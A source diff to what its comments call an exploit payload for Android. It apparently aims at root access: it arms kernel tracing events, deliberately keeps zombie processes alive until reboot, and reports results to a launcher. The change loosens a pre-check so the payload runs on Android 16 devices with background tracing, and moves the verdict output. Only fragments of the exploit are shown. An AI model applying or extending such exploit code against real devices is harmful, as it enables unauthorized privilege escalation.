@@ -49,14 +49,23 @@ static int save_trace(void)
     if (!f) return -1;
     ok &= fscanf(f, "%d", &saved_buffer) == 1;
     fclose(f);
-    /* Refuse to clear an active trace session or existing event triggers. */
+    /*
+     * Refuse pre-existing event triggers: they mean another exploit/trace
+     * setup already owns the kmem events this payload is about to drive.
+     * tracing_on itself may legitimately be 1: Android 16 keeps a continuous
+     * system-triggered perfetto trace running on the root instance whenever
+     * an app registers profiling triggers, so refusing saved_tracing != 0
+     * made the payload fail with UNSAFE_STATE/tracing on every such device.
+     * Save the value and let restore_trace() put buffer_size_kb and
+     * tracing_on back on exit.
+     */
     f = fopen(TR "/events/kmem/rss_stat/trigger", "r");
     if (!f) return -1;
     char line[256];
     while (fgets(line, sizeof(line), f))
         if (line[0] != '#' && line[0] != '\n') ok = 0;
     fclose(f);
-    return ok && !saved_tracing ? 0 : -1;
+    return ok ? 0 : -1;
 }
 
 static int profile_check(void)
@@ -275,13 +284,19 @@ int main(int argc, char **argv)
     if (waitpid(rep.rsuid, &st, 0) != rep.rsuid) park_forever("worker wait failed");
     trace_stop();
     logf("[+] worker exit=%#x held=%d\n", st, g_held);
+    /*
+     * Emit the verdict BEFORE parking.  park_forever() detaches into its
+     * own session and sleeps until reboot on purpose: the held zombies must
+     * never be reaped by init.  That also means this process never exits,
+     * so the RMP launcher cannot wait for an exit code -- the success (or
+     * failure) verdict in the log is the ONLY completion signal it gets.
+     */
+    if (WIFEXITED(st) && WEXITSTATUS(st) == 0)
+        rmp_emit_verdict(RMP_REASON_OK, 1, 0, "done", 1, "complete");
+    else
+        rmp_emit_verdict(RMP_REASON_NO_OBSERVED_EFFECT, 0, 1, "su", 1,
+                         "not_needed");
     if (g_held) park_forever("worker ended; stale timer holder remains until reboot");
     free(raw);
-    if (WIFEXITED(st) && WEXITSTATUS(st) == 0) {
-        rmp_emit_verdict(RMP_REASON_OK, 1, 0, "done", 1, "complete");
-        return 0;
-    }
-    rmp_emit_verdict(RMP_REASON_NO_OBSERVED_EFFECT, 0, 1, "su", 1,
-                     "not_needed");
     return WIFEXITED(st) ? WEXITSTATUS(st) : 1;
 }
